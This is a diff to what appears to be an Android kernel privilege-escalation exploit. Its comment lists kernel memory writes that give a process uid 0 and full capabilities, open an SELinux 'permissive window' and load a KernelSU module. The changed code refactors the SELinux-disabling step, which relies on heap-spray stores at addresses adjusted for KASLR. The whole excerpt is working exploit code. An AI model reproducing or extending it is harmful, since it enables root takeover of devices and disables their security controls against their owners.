@@ -8,7 +8,7 @@
  *   vr          task+0x00, task+0x28, tp+0x40  -> clear vr.ko tags
  *   cred        cred+0x04 .. +0x24             -> real uid 0, securebits 0
  *   caps        EV_PWR chain + zero effective  -> full bounding set
- *   selinux     selinux_state-7                -> permissive window
+ *   selinux     selinux_state-SELINUX_WINDOW_BACK -> permissive window
  *   ksud        child runs ksu_stage.sh        -> kernel module live
  *
  * Every kernel write is an oracle-confirmed store: the spray must be proven to
@@ -315,16 +315,10 @@ static int mode_run(void)
      * store was lost, the second line still appeared on the failure path.
      */
     {
-        unsigned long long target = 0;
         int st = 0;
 
-        if (selinux_window_target(g_slide, &target) != 0)
-            goto out;
-        if (write_store_retry(target, 1, g_spray, "selinux") != 0)
-            wlog("[!] selinux: window store not confirmed (%#llx); ksud may be denied\n",
-                 target);
-        else
-            wlog("[+] selinux: permissive window open at %#llx\n", target);
+        if (selinux_window_store(g_slide, g_spray) != 0)
+            wlog("[!] selinux: window store not confirmed; ksud may be denied\n");
 
         wlog("[+] waking child for ksud late-load (safemode=%d)\n", g_safemode);
         if (write(go_w, g_safemode ? "S" : "A", 1) != 1)
